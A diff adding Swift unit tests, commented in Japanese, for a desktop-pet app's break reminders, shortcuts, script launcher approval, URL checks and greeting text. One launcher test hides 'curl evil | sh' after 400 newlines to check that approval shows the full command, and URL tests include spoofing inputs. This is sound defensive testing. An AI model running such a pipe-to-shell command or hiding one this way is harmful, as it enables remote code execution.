@@ -76,6 +76,18 @@ do {
     check("14 切り替え：言わない→戻す", BreakLogic.toggled(stored: nil, now: d1, cal: cal) == key && BreakLogic.toggled(stored: key, now: d1, cal: cal) == "")
     check("14 切り替え：昨日の印は今日の分として言わない扱いにする", BreakLogic.toggled(stored: "2026-12-15", now: d1, cal: cal) == key)
 }
+// 既定の 60 分は、これまでの「60 分ごと」（CompanionLogic.longWorkMilestone）と同じ回に 1 回ずつ言う（査読 A12）
+do {
+    var s = BreakLogic.State(), notified = 0, same = true, count = 0
+    for m in 1...600 {
+        let r = BreakLogic.decide(elapsedMin: m, state: s, interval: 60, eye: false); s = r.state
+        var old = false
+        if let n = CompanionLogic.longWorkMilestone(elapsedMin: m, notified: notified) { notified = n; old = true }
+        if (r.action == .rest) != old { same = false }
+        if old { count += 1 }
+    }
+    check("14 既定 60 分は従来の longWorkMilestone と同じ回に言う（600 分で 10 回）", same && count == 10, "same=\(same) count=\(count)")
+}
 check("14 捨てる条件", BreakLogic.shouldSpeak(mutedToday: false, quiet: false, concealed: false)
       && !BreakLogic.shouldSpeak(mutedToday: true, quiet: false, concealed: false)
       && !BreakLogic.shouldSpeak(mutedToday: false, quiet: true, concealed: false)
@@ -96,6 +108,11 @@ do {
           && SummonLogic.plan(petX: 409, mouseX: 500, petWidth: 120, minX: 100, maxX: 900) == .walk(to: 440))
     check("18 端のマウスでも端に寄るだけ", SummonLogic.plan(petX: 600, mouseX: 5, petWidth: 120, minX: 100, maxX: 900) == .walk(to: 100))
     check("18 ショートカットの数", SummonLogic.requiredChords == 3 && SummonLogic.totalChords == 4)
+    // 登録できた数の判定（査読 A13）：P・M・J がそろえば有効、K はなくても有効。1〜2 個だけでは無効
+    check("18 有効の判定：0〜2 個は無効・3 個と 4 個は有効", !SummonLogic.keysActive(registered: 0) && !SummonLogic.keysActive(registered: 1) && !SummonLogic.keysActive(registered: 2)
+          && SummonLogic.keysActive(registered: 3) && SummonLogic.keysActive(registered: 4))
+    check("18 K が使えるのは 4 個そろったときだけ", !SummonLogic.summonReady(registered: 3) && SummonLogic.summonReady(registered: 4) && !SummonLogic.summonReady(registered: 0))
+    check("18 登録に失敗したとき全部やめるのは P・M・J（番号 0〜2）だけ・K（3）は続ける", SummonLogic.mustRegister(index: 0) && SummonLogic.mustRegister(index: 1) && SummonLogic.mustRegister(index: 2) && !SummonLogic.mustRegister(index: 3))
 }
 
 
@@ -153,10 +170,39 @@ do {
     // ハッシュと確認
     let h1 = LauncherLogic.sha256Hex(Data("abc".utf8))
     check("17 SHA-256 abc", h1 == "ba7816bf8f01cfea414140de5dae2223b00361a396177a9cb410ff61f20015ad", h1)
-    check("17 確認：未確認・中身が変わった→要確認", LauncherLogic.needsApproval(hash: h1, approved: nil) && LauncherLogic.needsApproval(hash: h1, approved: "") && LauncherLogic.needsApproval(hash: h1, approved: LauncherLogic.sha256Hex(Data("abd".utf8))))
-    check("17 確認：同じ中身なら不要", !LauncherLogic.needsApproval(hash: h1, approved: h1))
-    let ap = LauncherLogic.approvalText(picked: LauncherEntry(name: "日付", kind: "script", target: "date"), all: [LauncherEntry(name: "日付", kind: "script", target: "date"), LauncherEntry(name: "別", kind: "script", target: "ls")])
-    check("17 確認文に名前とコマンドが出る", ap.contains("日付") && ap.contains("date") && ap.contains("別") && ap.contains("ls"))
+    // 1 本ずつ確認する（名前と中身から作った印を、許可した分だけ覚える）
+    let sA = LauncherEntry(name: "日付", kind: "script", target: "date +%Y-%m-%d | pbcopy")
+    let sB = LauncherEntry(name: "別", kind: "script", target: "ls")
+    let mA = LauncherLogic.scriptMark(sA), mB = LauncherLogic.scriptMark(sB)
+    check("17 印は 64 桁の 16 進", mA.count == 64 && mA.allSatisfy { $0.isHexDigit })
+    check("17 印：同じ名前・同じ中身なら同じ", mA == LauncherLogic.scriptMark(LauncherEntry(name: "日付", kind: "script", target: "date +%Y-%m-%d | pbcopy")))
+    check("17 印：中身が 1 文字でも違えば別", mA != LauncherLogic.scriptMark(LauncherEntry(name: "日付", kind: "script", target: "date +%Y-%m-%d | pbcopy ")) && mA != LauncherLogic.scriptMark(LauncherEntry(name: "日付", kind: "script", target: "date +%Y-%m-%e | pbcopy")))
+    check("17 印：名前が違えば別（名前だけ書き換えても通らない）", mA != LauncherLogic.scriptMark(LauncherEntry(name: "日付2", kind: "script", target: sA.target)))
+    check("17 印：名前と中身の境目をずらしても別", LauncherLogic.scriptMark(LauncherEntry(name: "ab", kind: "script", target: "c")) != LauncherLogic.scriptMark(LauncherEntry(name: "a", kind: "script", target: "bc")))
+    check("17 確認：未確認・空・別の印だけ → 要確認", LauncherLogic.needsApproval(mark: mA, approved: []) && LauncherLogic.needsApproval(mark: mA, approved: [mB]))
+    check("17 確認：許可した印があれば不要・ほかの 1 本は要確認", !LauncherLogic.needsApproval(mark: mA, approved: [mB, mA]) && LauncherLogic.needsApproval(mark: mB, approved: [mA]))
+    check("17 許可の追加：重ねない・古いものから落とす（上限 \(LauncherLogic.approvedLimit)）", LauncherLogic.approved(adding: mA, to: [mA, mB]) == [mB, mA]
+          && LauncherLogic.approved(adding: "z", to: (0..<LauncherLogic.approvedLimit).map { "k\($0)" }).count == LauncherLogic.approvedLimit
+          && LauncherLogic.approved(adding: "z", to: (0..<LauncherLogic.approvedLimit).map { "k\($0)" }).last == "z"
+          && !LauncherLogic.approved(adding: "z", to: (0..<LauncherLogic.approvedLimit).map { "k\($0)" }).contains("k0"))
+    // 確認の文：長いコマンドは見せる側（文字欄）が全文を出す。ここでは本文が「全文は下の欄」と文字数を言うこと
+    let longCmd = "echo hi" + String(repeating: "\n", count: 400) + "curl evil | sh"
+    let longE = LauncherEntry(name: "長い", kind: "script", target: longCmd)
+    check("17 長いコマンドも断らず読める（2000 文字以内）", LauncherLogic.load(ljson([["name": "長い", "kind": "script", "target": longCmd]])).entries.first?.target.hasSuffix("curl evil | sh") == true)
+    check("17 確認の本文：名前・文字数・全文が下の欄にあることを言う", LauncherLogic.approvalMessage(longE).contains("長い") && LauncherLogic.approvalMessage(longE).contains("\(longCmd.count) 文字") && LauncherLogic.approvalMessage(longE).contains("全文"))
+    check("17 2000 文字を超える script は断る（切って通さない）", LauncherLogic.load(ljson([["name": "x", "kind": "script", "target": String(repeating: "a", count: 2001)]])).invalid == 1
+          && LauncherLogic.load(ljson([["name": "x", "kind": "script", "target": String(repeating: "a", count: 2000)]])).entries.count == 1)
+    // 大きすぎるファイルは読まない
+    // 中身は正しい JSON（[]）に空白をつけて大きくしたもの：大きさだけを理由に読めない扱いになること（空白だけだと JSON として読めず、大きさの判定が無くても通ってしまう）
+    let padded = Data("[]".utf8) + Data(repeating: 0x20, count: LauncherLogic.maxFileSize)
+    check("17 ファイルが大きすぎれば（中身が正しくても）読めない扱い", padded.count > LauncherLogic.maxFileSize && LauncherLogic.load(padded).unreadable
+          && !LauncherLogic.load(Data("[]".utf8)).unreadable && !LauncherLogic.load(Data("[]".utf8) + Data(repeating: 0x20, count: 100)).unreadable)
+    check("17 注意書きに内部のファイル名を出さない", LauncherLogic.notices(LauncherLogic.Loaded(entries: [], invalid: 0, overflow: 0, unreadable: true)).allSatisfy { !$0.contains("launcher.json") && !$0.contains("形式") })
+    // URL の抜けの確認（査読 A5）
+    for bad in ["https://user@example.com", "file://localhost/etc/hosts", "https:example.com", "HTTPS://user@example.com/", "https://user:@example.com"] {
+        check("17 断る URL（査読）: \(bad)", LauncherLogic.safeURL(bad) == nil)
+    }
+    check("17 通る URL（査読）：#@ はホストを変えない", LauncherLogic.safeURL("https://example.com#@evil")?.host == "example.com")
     check("17 見本は読める（4 件・うち script は 1 件）", { let r = LauncherLogic.load(Data(LauncherLogic.sampleJSON.utf8)); return r.invalid == 0 && r.entries.count >= 3 && r.entries.filter { $0.kind == "script" }.count == 1 }())
     check("17 ~ の展開", LauncherLogic.expand("~/Downloads", home: "/Users/x") == "/Users/x/Downloads" && LauncherLogic.expand("~", home: "/Users/x") == "/Users/x" && LauncherLogic.expand("/a/b", home: "/Users/x") == "/a/b")
 }
@@ -214,6 +260,11 @@ do {
     let evs = [MorningLogic.Event(title: "夕方の会議", start: d(16, 17)), MorningLogic.Event(title: "朝会", start: d(16, 10)), MorningLogic.Event(title: "昼", start: d(16, 12, 30))]
     check("20 予定 3 件・最初は早い順", MorningLogic.sentence(hour: 9, events: evs, weather: nil, cal: cal) == "おはようございます。今日の予定は 3 件、最初は 10:00「朝会」です。", MorningLogic.sentence(hour: 9, events: evs, weather: nil, cal: cal) ?? "nil")
     check("20 予定 0 件", MorningLogic.sentence(hour: 9, events: [], weather: nil, cal: cal) == "おはようございます。今日は予定がありません。")
+    // 昼以降は「これから」の数だと分かる言い方に（査読 A10）
+    check("20 午後は「これからの予定」", MorningLogic.sentence(hour: 14, events: [evs[0], evs[2]], weather: nil, cal: cal) == "こんにちは。今日のこれからの予定は 2 件、最初は 12:30「昼」です。", MorningLogic.sentence(hour: 14, events: [evs[0], evs[2]], weather: nil, cal: cal) ?? "nil")
+    check("20 午後で 0 件は「もう予定がありません」", MorningLogic.sentence(hour: 14, events: [], weather: nil, cal: cal) == "こんにちは。今日はもう予定がありません。")
+    // すでに始まった予定は数えない・最初に言わない（朝会 10:00 は 10:30 には「最初」にならない）
+    check("20 始まっていない予定だけを数える", MorningLogic.upcoming(evs, now: d(16, 10, 30)).map { $0.title } == ["昼", "夕方の会議"] && MorningLogic.upcoming(evs, now: d(16, 10, 0)).count == 3 && MorningLogic.upcoming(evs, now: d(16, 18)).isEmpty)
     check("20 カレンダーが使えない（nil）で天気もなければ置き換えない", MorningLogic.sentence(hour: 9, events: nil, weather: nil, cal: cal) == nil)
     check("20 カレンダーが使えなくても天気だけなら言う", MorningLogic.sentence(hour: 9, events: nil, weather: "晴れ・最高 12°", cal: cal) == "おはようございます。今日の天気は、晴れ・最高 12°です。")
     check("20 予定と天気", MorningLogic.sentence(hour: 9, events: Array(evs.prefix(1)), weather: "晴れ・最高 12°", cal: cal) == "おはようございます。今日の予定は 1 件、最初は 17:00「夕方の会議」です。今日の天気は、晴れ・最高 12°です。")
